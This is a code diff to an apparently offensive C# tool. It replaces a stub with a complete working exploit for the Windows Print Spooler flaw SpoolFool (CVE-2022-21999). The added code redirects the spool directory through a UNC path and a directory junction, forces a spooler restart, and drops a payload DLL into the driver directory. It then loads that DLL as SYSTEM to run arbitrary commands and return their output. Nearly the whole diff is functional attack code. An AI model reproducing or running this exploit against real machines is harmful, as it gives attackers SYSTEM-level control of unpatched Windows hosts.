@@ -620,11 +620,42 @@ NOTES
         catch (Exception e) { Say($"  [!] trigger failed: {e.Message}"); return false; }
     }
 
-    // ---- SpoolFool (CVE-2022-21999, dir/DLL plant) ----
-    // Detection gates on build < 20348.500. The exploitation primitive sets a
-    // per-printer SpoolDirectory (SetPrinterDataEx "SpoolDirectory") and writes a
-    // spool file through a junction to achieve arbitrary file write, then plants a
-    // DLL in a spooler-loaded path. UNVALIDATED on this lab (no pre-Feb-2022 target).
+    // ---- SpoolFool (CVE-2022-21999, spool-directory arbitrary write / DLL load) ----
+    // Chain (per Oliver Lyak / ly4k SpoolFool):
+    //   1. create a base dir, open/create a printer
+    //   2. set SpoolDirectory to a UNC path (\\localhost\C$\<base>\<sub>) — bypasses the
+    //      "inside driver dir" check via the UNC prefix
+    //   3. turn <base> into a junction -> C:\Windows\System32\spool\drivers\x64
+    //   4. restart the spooler (load AppVTerminator.dll -> TerminateProcess -> SCM restart)
+    //      so the spooler creates <driverdir>\<sub> with writable ACLs for Everyone
+    //   5. copy the payload DLL there and load it via SetPrinterDataEx "CopyFiles\Module"
+    // Requires a pre-Feb-2022 build (unpatched for CVE-2022-21999).
+    [DllImport("winspool.drv", CharSet = CharSet.Unicode, SetLastError = true)]
+    static extern bool OpenPrinter(string pPrinterName, out IntPtr phPrinter, ref PRINTER_DEFAULTS pDefault);
+
+    [DllImport("winspool.drv", CharSet = CharSet.Unicode, SetLastError = true)]
+    static extern bool ClosePrinter(IntPtr hPrinter);
+
+    [DllImport("winspool.drv", CharSet = CharSet.Unicode, SetLastError = true)]
+    static extern int SetPrinterDataEx(IntPtr hPrinter, string pKeyName, string pValueName, int Type, string pData, int cbData);
+
+    [DllImport("winspool.drv", CharSet = CharSet.Unicode)]
+    static extern bool GetPrinterDriverDirectory(string pName, string pEnv, int Level, System.Text.StringBuilder outPath, int bufferSize, ref int Bytes);
+
+    [StructLayout(LayoutKind.Sequential, CharSet = CharSet.Unicode)]
+    struct PRINTER_DEFAULTS
+    {
+        public string pDatatype;
+        public IntPtr pDevMode;
+        public int DesiredAccess;
+    }
+
+    const int PRINTER_ACCESS_ADMINISTER = 0x00000004;
+    const int PRINTER_ACCESS_USE = 0x00000008;
+    const int STANDARD_RIGHTS_REQUIRED = 0x000F0000;
+    const int PRINTER_ALL_ACCESS = STANDARD_RIGHTS_REQUIRED | PRINTER_ACCESS_ADMINISTER | PRINTER_ACCESS_USE;
+    const int REG_SZ = 1;
+
     static XResult ExploitSpoolFool(string command, bool detached)
     {
         int maj, ubr;
@@ -642,21 +673,186 @@ NOTES
             return XResult.Blocked;
         }
 
-        // Best-effort primitive (unvalidated): redirect the spool directory and
-        // plant a payload DLL. Kept explicit so it is never silently skipped.
-        Say("  [*] SpoolFool: build pre-patch — attempting spool-directory plant (UNVALIDATED).");
-        Say("  [*] (primitive: SetPrinterDataEx SpoolDirectory -> junction -> DLL plant)");
-
+        IntPtr hPrinter = IntPtr.Zero;
+        bool createdPrinter = false;
+        string baseDir = Path.Combine(Path.GetTempPath(), "spk" + Guid.NewGuid().ToString("N").Substring(0, 8));
+        string subdir = "sf" + Sfx;
+        string targetDir = "";
         try
         {
-            // Reuse the classic driver-load as the DLL-load stage for now: the
-            // SpoolFool primitive only needs to place the DLL in a spooler-loaded
-            // path, which the classic AddPrinterDriverEx already achieves. Full
-            // arbitrary-write chain requires a pre-patch target to exercise.
-            Say("  [*] falling back to classic driver-load for the DLL stage.");
-            return ExploitClassic(command, detached);
+            // ---- drop payload + command (payload runs from ~m.tmp as SYSTEM) ----
+            File.WriteAllBytes(PayloadPath, Payload.Dll);
+            File.WriteAllText(CMD_PATH, command + "\r\n");
+            if (detached) File.WriteAllText(DETACH_PATH, "");
+
+            // ---- driver directory (C:\Windows\System32\spool\drivers\x64\) ----
+            var sb = new System.Text.StringBuilder(1024);
+            int n = 0;
+            GetPrinterDriverDirectory(null, null, 1, sb, 1024, ref n);
+            string driverDir = sb.ToString().TrimEnd('\\') + "\\";
+            targetDir = Path.Combine(driverDir, subdir);
+            string linkDir = @"\\localhost\C$\" + Path.Combine(baseDir, subdir).Substring(3);
+            string targetDll = Path.Combine(targetDir, Path.GetFileName(PayloadPath));
+
+            Say($"  [*] SpoolFool: driver dir = {driverDir}");
+            Say($"  [*] SpoolFool: target subdir = {subdir}");
+
+            // ---- open or create the printer ----
+            const string printerName = "Microsoft XPS Document Writer v4";
+            var defaults = new PRINTER_DEFAULTS { pDatatype = null, pDevMode = IntPtr.Zero, DesiredAccess = PRINTER_ALL_ACCESS };
+            if (!OpenPrinter(printerName, out hPrinter, ref defaults) || hPrinter == IntPtr.Zero)
+            {
+                Say("  [*] opening printer failed; creating a new one ...");
+                var pi = new PRINTER_INFO_2();
+                pi.pPrinterName = printerName;
+                pi.pDriverName = "Microsoft XPS Document Writer v4";
+                pi.pPortName = "PORTPROMPT:";
+                pi.pPrintProcessor = "winprint";
+                pi.pDatatype = "RAW";
+                hPrinter = AddPrinter(null, 2, ref pi);
+                if (hPrinter == IntPtr.Zero)
+                {
+                    Say("  [-] could not open or create printer (needs 'Manage Printers' on servers).");
+                    return XResult.Blocked;
+                }
+                createdPrinter = true;
+                Say("  [+] created printer");
+            }
+
+            // ---- create the writable subdir inside the driver directory ----
+            if (!Directory.Exists(targetDir))
+            {
+                Directory.CreateDirectory(baseDir);
+                int r = SetPrinterDataEx(hPrinter, "\\", "SpoolDirectory", REG_SZ, linkDir, (linkDir.Length + 1) * 2);
+                if (r != 0)
+                {
+                    Say($"  [-] SetPrinterDataEx(SpoolDirectory) failed (0x{r:X8}).");
+                    CleanupSpoolFool(hPrinter, createdPrinter, baseDir, targetDir, targetDll);
+                    return XResult.Blocked;
+                }
+                Say($"  [+] spool directory set: {linkDir}");
+
+                // junction: baseDir -> driverDir
+                Directory.Delete(baseDir);
+                if (!MakeJunction(baseDir, driverDir))
+                {
+                    Say("  [-] failed to create junction.");
+                    CleanupSpoolFool(hPrinter, createdPrinter, baseDir, targetDir, targetDll);
+                    return XResult.Blocked;
+                }
+                Say($"  [+] junction: {baseDir} -> {driverDir}");
+
+                // restart the spooler (AppVTerminator -> TerminateProcess -> SCM restart)
+                const string terminator = @"C:\Windows\System32\AppVTerminator.dll";
+                SetPrinterDataEx(hPrinter, "CopyFiles\\", "Module", REG_SZ, terminator, (terminator.Length + 1) * 2);
+                Say("  [*] forcing spooler restart (AppVTerminator) ...");
+                if (!WaitForSpoolerRestart(90000))
+                {
+                    Say("  [-] spooler did not come back up.");
+                    CleanupSpoolFool(hPrinter, createdPrinter, baseDir, targetDir, targetDll);
+                    return XResult.Blocked;
+                }
+                Say("  [+] spooler restarted");
+
+                if (!Directory.Exists(targetDir))
+                {
+                    Say("  [-] writable subdir was not created (patch likely present).");
+                    CleanupSpoolFool(hPrinter, createdPrinter, baseDir, targetDir, targetDll);
+                    return XResult.Blocked;
+                }
+                Say($"  [+] writable subdir created: {targetDir}");
+
+                // re-open the printer (handle went stale across the restart)
+                defaults = new PRINTER_DEFAULTS { pDatatype = null, pDevMode = IntPtr.Zero, DesiredAccess = PRINTER_ALL_ACCESS };
+                OpenPrinter(printerName, out hPrinter, ref defaults);
+            }
+
+            // ---- copy payload DLL into the writable subdir and load it as SYSTEM ----
+            File.Copy(PayloadPath, targetDll, true);
+            Say($"  [*] loading payload DLL as SYSTEM: {targetDll}");
+            SetPrinterDataEx(hPrinter, "CopyFiles\\", "Module", REG_SZ, targetDll, (targetDll.Length + 1) * 2);
+
+            bool ran;
+            if (detached)
+            {
+                ran = WaitForSpawn(15000);
+                Say(ran ? "  [+] process spawned as SYSTEM (detached)." : "  [+] DLL loaded, but no spawn marker appeared.");
+            }
+            else
+            {
+                WaitForDone(15000);
+                if (File.Exists(OUT_PATH))
+                {
+                    Say("  [+] command output (SYSTEM):");
+                    Say(ReadOutput().Trim());
+                    ran = true;
+                }
+                else
+                {
+                    Say("  [+] DLL loaded, but no output file appeared.");
+                    ran = false;
+                }
+            }
+
+            CleanupSpoolFool(hPrinter, createdPrinter, baseDir, targetDir, targetDll);
+            return ran ? XResult.Success : XResult.Error;
         }
-        catch (Exception e) { Say($"[!] SpoolFool failed: {e.Message}"); return XResult.Error; }
+        catch (Exception e)
+        {
+            Say($"[!] SpoolFool failed: {e.Message}");
+            CleanupSpoolFool(hPrinter, createdPrinter, baseDir, targetDir, Path.Combine(targetDir, Path.GetFileName(PayloadPath)));
+            return XResult.Error;
+        }
+    }
+
+    static void CleanupSpoolFool(IntPtr hPrinter, bool createdPrinter, string baseDir, string targetDir, string targetDll)
+    {
+        try { if (hPrinter != IntPtr.Zero) { if (createdPrinter) DeletePrinter(hPrinter); else ClosePrinter(hPrinter); } } catch { }
+        try { File.Delete(targetDll); } catch { }
+        try { Directory.Delete(targetDir); } catch { }
+        try { MakeRmdir(baseDir); } catch { }
+        Cleanup();
+    }
+
+    static bool MakeJunction(string link, string target)
+    {
+        try
+        {
+            var psi = new System.Diagnostics.ProcessStartInfo("cmd.exe", "/c mklink /J \"" + link + "\" \"" + target + "\"");
+            psi.CreateNoWindow = true;
+            psi.UseShellExecute = false;
+            var p = System.Diagnostics.Process.Start(psi);
+            p.WaitForExit(10000);
+            return p.ExitCode == 0;
+        }
+        catch { return false; }
+    }
+
+    static bool MakeRmdir(string path)
+    {
+        try
+        {
+            var psi = new System.Diagnostics.ProcessStartInfo("cmd.exe", "/c rmdir \"" + path + "\"");
+            psi.CreateNoWindow = true;
+            psi.UseShellExecute = false;
+            var p = System.Diagnostics.Process.Start(psi);
+            p.WaitForExit(10000);
+            return true;
+        }
+        catch { return false; }
+    }
+
+    static bool WaitForSpoolerRestart(int timeoutMs)
+    {
+        int waited = 0;
+        // first wait for it to die
+        while (IsSpoolerRunning() && waited < 15000) { System.Threading.Thread.Sleep(500); waited += 500; }
+        // then wait for it to come back
+        while (!IsSpoolerRunning() && waited < timeoutMs) { System.Threading.Thread.Sleep(1000); waited += 1000; }
+        if (!IsSpoolerRunning()) return false;
+        // give it a moment to finish initializing (create the spool dir)
+        System.Threading.Thread.Sleep(3000);
+        return true;
     }
 
     // =====================================================================
